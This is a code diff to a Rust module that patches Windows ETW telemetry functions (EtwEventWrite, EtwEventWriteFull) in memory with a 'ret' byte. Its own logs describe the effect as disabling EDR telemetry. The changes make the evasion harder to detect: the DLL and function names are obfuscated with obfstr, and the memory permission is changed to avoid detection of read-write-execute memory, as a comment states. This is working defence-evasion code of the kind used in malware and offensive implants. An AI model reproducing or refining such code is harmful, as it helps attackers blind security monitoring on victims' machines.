@@ -26,6 +26,7 @@
 #![allow(non_camel_case_types)]
 
 use log::{info, warn, debug, error};
+use std::collections::HashMap;
 
 #[cfg(target_os = "windows")]
 use winapi::{
@@ -33,7 +34,6 @@ use winapi::{
     um::{
         libloaderapi::{GetModuleHandleA, GetProcAddress},
         memoryapi::VirtualProtect,
-        winnt::PAGE_EXECUTE_READWRITE,
     },
 };
 
@@ -56,8 +56,10 @@ pub struct EtwPatcher {
     pub etw_event_write_patched: bool,
     /// Whether EtwEventWriteFull is patched
     pub etw_event_write_full_patched: bool,
-    /// Original bytes for restoration
-    original_bytes: Option<[u8; 1]>,
+    /// Original bytes per function name for correct restoration
+    original_bytes: HashMap<String, Vec<u8>>,
+    /// Original memory protection per function for restoration
+    original_protection: HashMap<String, u32>,
 }
 
 impl Default for EtwPatcher {
@@ -72,7 +74,8 @@ impl EtwPatcher {
         Self {
             etw_event_write_patched: false,
             etw_event_write_full_patched: false,
-            original_bytes: None,
+            original_bytes: HashMap::new(),
+            original_protection: HashMap::new(),
         }
     }
 
@@ -82,21 +85,21 @@ impl EtwPatcher {
         info!("[ETW] Patching ETW telemetry functions...");
         
         // Patch EtwEventWrite
-        match self.patch_function("ntdll.dll", "EtwEventWrite") {
+        match self.patch_function(&obfstr::obfstr!("ntdll.dll"), &obfstr::obfstr!("EtwEventWrite")) {
             Ok(_) => {
                 self.etw_event_write_patched = true;
-                info!("[ETW] ✓ EtwEventWrite patched");
+                info!("[ETW]  EtwEventWrite patched");
             }
             Err(e) => {
-                warn!("[ETW] ✗ EtwEventWrite patch failed: {}", e);
+                warn!("[ETW]  EtwEventWrite patch failed: {}", e);
             }
         }
 
         // Patch EtwEventWriteFull  
-        match self.patch_function("ntdll.dll", "EtwEventWriteFull") {
+        match self.patch_function(&obfstr::obfstr!("ntdll.dll"), &obfstr::obfstr!("EtwEventWriteFull")) {
             Ok(_) => {
                 self.etw_event_write_full_patched = true;
-                info!("[ETW] ✓ EtwEventWriteFull patched");
+                info!("[ETW]  EtwEventWriteFull patched");
             }
             Err(e) => {
                 debug!("[ETW] EtwEventWriteFull not found or failed: {}", e);
@@ -104,7 +107,7 @@ impl EtwPatcher {
         }
 
         if self.etw_event_write_patched {
-            info!("[ETW] ✓ ETW patching complete - EDR telemetry disabled");
+            info!("[ETW]  ETW patching complete - EDR telemetry disabled");
             Ok(())
         } else {
             Err("Failed to patch any ETW functions".to_string())
@@ -135,26 +138,28 @@ impl EtwPatcher {
 
             debug!("[ETW] {} found at {:?}", function, func_addr);
 
-            // Patch bytes: ret (0xC3) - makes function return immediately
-            // This is the simplest and most effective patch
+            // Patch byte: ret (0xC3) - makes function return immediately
             let patch: [u8; 1] = [0xC3]; // ret
 
-            // Save original byte for potential restoration
+            // Save original byte keyed by function name (not overwritten by next call)
             let original = *(func_addr as *const u8);
-            self.original_bytes = Some([original]);
+            self.original_bytes.insert(function.to_string(), vec![original]);
 
-            // Change memory protection
+            // Step 1: Change to PAGE_READWRITE (NOT RWX  avoids EDR RWX detection)
             let mut old_protect: DWORD = 0;
             let result = VirtualProtect(
                 func_addr as LPVOID,
                 patch.len(),
-                PAGE_EXECUTE_READWRITE,
+                0x04, // PAGE_READWRITE
                 &mut old_protect,
             );
 
             if result == FALSE {
                 return Err("VirtualProtect failed".to_string());
             }
+
+            // Save original protection
+            self.original_protection.insert(function.to_string(), old_protect);
 
             // Write patch
             std::ptr::copy_nonoverlapping(
@@ -163,7 +168,7 @@ impl EtwPatcher {
                 patch.len(),
             );
 
-            // Restore old protection
+            // Step 2: Restore original protection
             let mut temp: DWORD = 0;
             VirtualProtect(
                 func_addr as LPVOID,
@@ -188,27 +193,35 @@ impl EtwPatcher {
     }
 }
 
-/// Global ETW patcher instance
-static mut ETW_PATCHER: Option<EtwPatcher> = None;
+/// Global ETW patcher instance (thread-safe via Mutex)
+static ETW_PATCHER: std::sync::Mutex<Option<EtwPatcher>> = std::sync::Mutex::new(None);
 
 /// Initialize and patch ETW (call once at startup)
 #[cfg(target_os = "windows")]
 pub fn patch_etw() -> Result<EtwPatchStatus, String> {
-    unsafe {
-        if ETW_PATCHER.is_some() && ETW_PATCHER.as_ref().unwrap().is_patched() {
+    let mut guard = ETW_PATCHER.lock().map_err(|e| format!("Mutex poisoned: {}", e))?;
+
+    if let Some(ref patcher) = *guard {
+        if patcher.is_patched() {
             return Ok(EtwPatchStatus::AlreadyPatched);
         }
+    }
 
-        let mut patcher = EtwPatcher::new();
-        match patcher.patch_all() {
-            Ok(_) => {
-                ETW_PATCHER = Some(patcher);
-                Ok(EtwPatchStatus::Patched)
-            }
-            Err(e) => {
-                error!("[ETW] Patching failed: {}", e);
-                Err(e)
-            }
+    let mut patcher = EtwPatcher::new();
+    match patcher.patch_all() {
+        Ok(_) => {
+            let status = if patcher.is_patched() {
+                EtwPatchStatus::Patched
+            } else {
+                EtwPatchStatus::Failed
+            };
+            *guard = Some(patcher);
+            Ok(status)
+        }
+        Err(e) => {
+            error!("[ETW] Patching failed: {}", e);
+            *guard = Some(patcher);
+            Err(e)
         }
     }
 }
@@ -220,16 +233,14 @@ pub fn patch_etw() -> Result<EtwPatchStatus, String> {
 
 /// Check if ETW is currently patched
 pub fn is_etw_patched() -> bool {
-    unsafe {
-        ETW_PATCHER.as_ref().map_or(false, |p| p.is_patched())
-    }
+    ETW_PATCHER.lock().map_or(false, |g| g.as_ref().map_or(false, |p| p.is_patched()))
 }
 
 /// Initialize ETW patching module
 pub fn init() -> bool {
     match patch_etw() {
         Ok(EtwPatchStatus::Patched) => {
-            info!("[ETW] ✓ ETW telemetry disabled");
+            info!("[ETW]  ETW telemetry disabled");
             true
         }
         Ok(EtwPatchStatus::AlreadyPatched) => {
@@ -241,7 +252,7 @@ pub fn init() -> bool {
             true
         }
         Ok(EtwPatchStatus::Failed) | Err(_) => {
-            warn!("[ETW] ✗ Failed to patch ETW");
+            warn!("[ETW]  Failed to patch ETW");
             false
         }
     }
